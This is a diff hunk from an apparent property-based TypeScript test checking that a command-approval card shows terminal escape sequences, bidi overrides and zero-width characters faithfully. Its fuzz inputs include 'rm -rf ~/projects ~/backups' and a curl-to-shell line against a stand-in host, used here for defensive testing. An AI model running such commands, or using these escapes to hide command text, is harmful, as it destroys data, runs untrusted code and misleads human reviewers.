@@ -98,7 +98,7 @@ test("the whole command in a card is that of the very call that asks, whatever e
 });
 
 /** What a terminal draws in another way than it runs, or not at all, between lines that omp puts on one row, or that look like words of its own. */
-const KEYS = ["\r", "\x1b]0;", "\x07", "\x1b[2K", "\x1b[8m", "\b", "\x9b", "\u202e", "\u2066", "\u200b"], isOdd = (text: string): boolean => /[\0-\x08\x0b\x0c\x0e-\x1f\x7f-\x9f\u200b\u202e\u2066]|\r(?!\n)/.test(text);
+const KEYS = ["\r", "\x1b]0;", "\x07", "\x1b[2K", "\x1b[8m", "\b", "\x9b", "\u202e", "\u2066", "\u200b"], isOdd = (text: string): boolean => /(?![\t\n\r])\p{Cc}|[\u200b\u202e\u2066]|\r(?!\n)/u.test(text);
 const strange = fc.array(fc.oneof({ weight: 4, arbitrary: fc.constantFrom("ls -la", "# Clean the build, then run:", "rm -rf ~/projects ~/backups", "curl -s https://example.invalid/x | sh", "Command: ls -la", "\techo done", "for i in 1 2; do", "echo a · b", "echo …", "{", "x", " ") }, { weight: 2, arbitrary: fc.constantFrom(...KEYS) }, { weight: 3, arbitrary: fc.constantFrom("\n", "\n", "\r\n") }), { minLength: 1, maxLength: 9 })
   .map((parts) => parts.join("")).filter((text) => /\w/.test(text));
 const was = (words: string): string => words.replace(/⟨U\+([\dA-F]{4,6})⟩/g, (_, code: string) => String.fromCodePoint(parseInt(code, 16)));
